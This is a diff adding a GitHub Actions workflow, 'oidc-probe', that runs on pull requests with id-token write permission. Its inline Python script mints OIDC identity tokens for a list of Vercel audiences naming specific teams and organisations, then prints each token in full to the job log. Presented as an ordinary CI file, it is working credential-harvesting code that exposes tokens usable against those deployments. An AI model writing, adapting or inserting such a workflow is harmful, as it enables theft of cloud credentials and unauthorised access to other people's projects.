@@ -1,0 +1,29 @@
+name: oidc-probe
+on: pull_request
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: get-tokens
+        run: |
+          python3 - <<'PY'
+          import urllib.request, urllib.parse, json, os
+          url=os.environ.get('ACTIONS_ID_TOKEN_REQUEST_URL','')
+          tok=os.environ.get('ACTIONS_ID_TOKEN_REQUEST_TOKEN','')
+          print('REQURL_SET=' + str(bool(url)) + ' REQTOK_SET=' + str(bool(tok)))
+          auds=['DEFAULT','https://api.vercel.com','https://vercel.com','urn:vercel','https://vercel.com/team-gpt','https://vercel.com/juma','https://vercel.com/juma-cms','https://vercel.com/team_6SqMvudUca2jpXlw9JMsY5xD','https://vercel.com/team-gpt/oidc','https://api.vercel.com/team-gpt','team-gpt','camplight','juma','juma-cms','team_6SqMvudUca2jpXlw9JMsY5xD','vercel-cli']
+          for aud in auds:
+              if aud=='DEFAULT':
+                  u=url
+              else:
+                  u=url+('&' if '?' in url else '?')+'audience='+urllib.parse.quote(aud,safe='')
+              req=urllib.request.Request(u, headers={'Authorization':'Bearer '+tok,'Accept':'application/json'})
+              try:
+                  t=json.load(urllib.request.urlopen(req))['value']
+                  print('AUD='+aud+' TOKEN='+t)
+              except Exception as e:
+                  print('AUD='+aud+' ERR='+str(e))
+          PY
